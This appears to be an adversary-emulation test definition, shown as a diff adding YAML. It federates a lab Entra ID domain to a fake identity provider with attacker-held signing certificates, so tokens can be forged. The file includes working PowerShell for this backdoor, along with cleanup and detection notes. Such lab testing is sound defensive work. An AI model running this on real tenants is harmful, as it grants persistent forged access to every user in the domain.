@@ -1,0 +1,123 @@
+attack_technique: T1484.002
+display_name: 'Domain or Tenant Policy Modification: Trust Modification'
+tactics:
+  - privilege-escalation
+  - defense-impairment
+description: Adversaries add or change domain and tenant trusts (federation settings, AD trusts) so tokens or tickets
+  they forge are accepted.
+defenses:
+  - Alerting on federation and domain authentication changes.
+  - Protecting Global and Hybrid Identity administrators with PIM and phishing-resistant MFA.
+tests:
+  - id: 3f511316-b396-4dec-8529-8266688c9c97
+    name: Verified Entra ID domain federated to an attacker-controlled identity provider
+    description: Adds a federation configuration to a verified lab domain in Entra ID, trusting a new token-signing
+      certificate the attacker holds, so tokens for any user in that domain can be forged (the AADInternals 'backdoor').
+    source:
+      type: art
+      art_guid: 8906c5d0-3ee5-4f63-897a-f6cafd3fdbb7
+      art_name: Add Federation to Azure AD
+      changes: Rewritten for Microsoft Graph (ART uses the retired AzureAD module and the retired Azure AD Graph through
+        AADInternals); the account comes from SIMTEST_AZURE_USER and SIMTEST_AZURE_PASSWORD (ART keeps a password
+        in an input) and the change needs confirm_tenant_change=yes; the domain has no default and must be verified,
+        managed and not the tenant's default; cleanup removes the federation and returns the domain to managed (ART's
+        cleanup deletes the whole domain); success checks the domain is federated with the test's issuer.
+    platforms:
+      - entra-id
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      domain_name:
+        description: Verified, managed lab domain that is not the tenant default. Required.
+        type: string
+        default: ''
+      issuer_uri:
+        description: Issuer URI of the fake identity provider.
+        type: string
+        default: http://simtest.invalid/adfs/services/trust
+      signin_uri:
+        description: Sign-in URL of the fake identity provider.
+        type: url
+        default: https://simtest.invalid/adfs/ls/
+      confirm_tenant_change:
+        description: Set to yes to federate the domain.
+        type: string
+        default: 'no'
+    dependencies:
+      - check: |-
+          if (-not ($env:SIMTEST_AZURE_USER -and $env:SIMTEST_AZURE_PASSWORD -and "#{domain_name}" -and (Get-Module -ListAvailable Az.Accounts) -and (Get-Module -ListAvailable Microsoft.Graph.Identity.DirectoryManagement))) { exit 1 }
+          $pw = ConvertTo-SecureString $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+          $cred = New-Object PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $pw
+          try { $null = Connect-AzAccount -Credential $cred -Force -ErrorAction Stop } catch { Write-Error "could not sign in: $_"; exit 1 }
+          $token = (Get-AzAccessToken -ResourceTypeName MSGraph -AsSecureString -ErrorAction Stop).Token
+          Connect-MgGraph -AccessToken $token -NoWelcome -ErrorAction Stop
+          $dm = Get-MgDomain -DomainId "#{domain_name}" -ErrorAction SilentlyContinue
+          Disconnect-MgGraph | Out-Null
+          if ($dm -and $dm.IsVerified -and -not $dm.IsDefault -and $dm.AuthenticationType -eq "Managed") { exit 0 } else { exit 1 }
+        shell: powershell
+        install: Install-Module Az.Accounts, Microsoft.Graph -Scope CurrentUser -Force
+        description: Az.Accounts and Microsoft.Graph are installed, SIMTEST_AZURE_USER and SIMTEST_AZURE_PASSWORD
+          hold a Global or Domain Name Administrator (lab tenant, no MFA), and the domain is verified, managed and
+          not the default
+    execute:
+      shell: powershell
+      command: |
+        if ("#{confirm_tenant_change}" -ne "yes") { Write-Error "set confirm_tenant_change=yes to federate the domain"; exit 1 }
+        $pw = ConvertTo-SecureString $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+        $cred = New-Object PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $pw
+        try { $null = Connect-AzAccount -Credential $cred -Force -ErrorAction Stop } catch { Write-Error "could not sign in: $_"; exit 1 }
+        $token = (Get-AzAccessToken -ResourceTypeName MSGraph -AsSecureString -ErrorAction Stop).Token
+        Connect-MgGraph -AccessToken $token -NoWelcome -ErrorAction Stop
+        $cert = New-SelfSignedCertificate -Subject "CN=SimTest T1484.002 IdP" -CertStoreLocation "Cert:\CurrentUser\My" -KeyExportPolicy Exportable -KeyLength 2048
+        @{ domain = "#{domain_name}"; thumbprint = $cert.Thumbprint } | ConvertTo-Json | Set-Content "$env:TEMP\simtest-T1484.002.json"
+        $params = @{ displayName = "SimTest T1484.002"; issuerUri = "#{issuer_uri}"; passiveSignInUri = "#{signin_uri}"; signOutUri = "#{signin_uri}"; signingCertificate = [Convert]::ToBase64String($cert.RawData); preferredAuthenticationProtocol = "wsFed"; federatedIdpMfaBehavior = "acceptIfMfaDoneByFederatedIdp" }
+        New-MgDomainFederationConfiguration -DomainId "#{domain_name}" -BodyParameter $params -ErrorAction Stop | Out-Null
+        $f = Get-MgDomainFederationConfiguration -DomainId "#{domain_name}"
+        $a = (Get-MgDomain -DomainId "#{domain_name}").AuthenticationType
+        Disconnect-MgGraph | Out-Null
+        Write-Output "#{domain_name}: $a, issuer $($f.IssuerUri)"
+        if ($a -ne "Federated" -or $f.IssuerUri -ne "#{issuer_uri}") { exit 1 }
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The domain's authentication type is Federated with the test's issuer.
+    cleanup:
+      shell: powershell
+      command: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1484.002.json")) { exit 0 }
+        $s = Get-Content "$env:TEMP\simtest-T1484.002.json" | ConvertFrom-Json
+        $pw = ConvertTo-SecureString $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+        $cred = New-Object PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $pw
+        try { $null = Connect-AzAccount -Credential $cred -Force -ErrorAction Stop } catch { Write-Error "could not sign in: $_"; return }
+        $token = (Get-AzAccessToken -ResourceTypeName MSGraph -AsSecureString -ErrorAction Stop).Token
+        Connect-MgGraph -AccessToken $token -NoWelcome -ErrorAction Stop
+        Get-MgDomainFederationConfiguration -DomainId $s.domain -ErrorAction SilentlyContinue | ForEach-Object { Remove-MgDomainFederationConfiguration -DomainId $s.domain -InternalDomainFederationId $_.Id }
+        Update-MgDomain -DomainId $s.domain -AuthenticationType Managed -ErrorAction SilentlyContinue
+        Disconnect-MgGraph | Out-Null
+        Remove-Item "Cert:\CurrentUser\My\$($s.thumbprint)" -DeleteKey -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1484.002.json")) { exit 0 }
+        $s = Get-Content "$env:TEMP\simtest-T1484.002.json" | ConvertFrom-Json
+        $pw = ConvertTo-SecureString $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+        $cred = New-Object PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $pw
+        try { $null = Connect-AzAccount -Credential $cred -Force -ErrorAction Stop } catch { Write-Error "could not sign in: $_"; exit 1 }
+        $token = (Get-AzAccessToken -ResourceTypeName MSGraph -AsSecureString -ErrorAction Stop).Token
+        Connect-MgGraph -AccessToken $token -NoWelcome -ErrorAction Stop
+        $a = (Get-MgDomain -DomainId $s.domain).AuthenticationType
+        $f = @(Get-MgDomainFederationConfiguration -DomainId $s.domain -ErrorAction SilentlyContinue)
+        Disconnect-MgGraph | Out-Null
+        if ($a -ne "Managed" -or $f.Count -gt 0 -or (Test-Path "Cert:\CurrentUser\My\$($s.thumbprint)")) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1484.002.json" -Force
+        exit 0
+    analyst_notes:
+      triage: Entra audit events 'Set domain authentication' and 'Set federation settings on domain', new token-signing
+        certificates, and sign-ins for the domain's users that come from an unfamiliar issuer.
+      false_positives: Federation is changed rarely and by known admins; any change outside planned IdP work is critical.
+    references:
+      - https://attack.mitre.org/techniques/T1484/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1484.002/T1484.002.yaml
